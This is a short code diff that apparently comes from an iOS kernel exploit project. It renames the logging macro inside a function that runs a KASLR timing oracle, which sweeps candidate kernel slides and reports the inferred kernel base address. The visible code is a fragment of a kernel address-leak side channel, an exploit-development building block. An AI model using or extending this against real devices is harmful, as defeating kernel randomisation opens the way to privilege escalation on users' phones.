@@ -550,7 +550,7 @@ static uint64_t get_time_ns(void) {
 }
 
 static void test_kaslr_oracle(void) {
-    L(@"[ORACLE] Starting KASLR Timing Oracle...");
+    ND(@"[ORACLE] Starting KASLR Timing Oracle...");
     
     // Typical unslid kernel base for iOS 27 arm64
     uint64_t unslid_base = 0xfffffff007004000; 
@@ -566,7 +566,7 @@ static void test_kaslr_oracle(void) {
     mach_port_t test_port;
     mach_port_allocate(mach_task_self(), MACH_PORT_RIGHT_RECEIVE, &test_port);
     
-    L(@"[ORACLE] Sweeping memory ranges...");
+    ND(@"[ORACLE] Sweeping memory ranges...");
     
     for (uint64_t slide = 0; slide < max_slide; slide += slide_step) {
         uint64_t min_time = UINT64_MAX;
@@ -594,7 +594,7 @@ static void test_kaslr_oracle(void) {
         if (min_time < best_min_time) {
             best_min_time = min_time;
             best_slide = slide;
-            L(@"[ORACLE] New best: slide=0x%llx (min_ns=%llu)", slide, min_time);
+            ND(@"[ORACLE] New best: slide=0x%llx (min_ns=%llu)", slide, min_time);
         }
     }
     
@@ -602,10 +602,10 @@ static void test_kaslr_oracle(void) {
     
     uint64_t final_base = unslid_base + best_slide;
     
-    L(@"[ORACLE] ========================================");
-    L(@"[ORACLE] WINNER: slide=0x%llx (min_ns=%llu)", best_slide, best_min_time);
-    L(@"[ORACLE] KERNEL BASE: 0x%llx", final_base);
-    L(@"[ORACLE] ========================================");
+    ND(@"[ORACLE] ========================================");
+    ND(@"[ORACLE] WINNER: slide=0x%llx (min_ns=%llu)", best_slide, best_min_time);
+    ND(@"[ORACLE] KERNEL BASE: 0x%llx", final_base);
+    ND(@"[ORACLE] ========================================");
 }
 // -------------------------------------------------------------------------
 
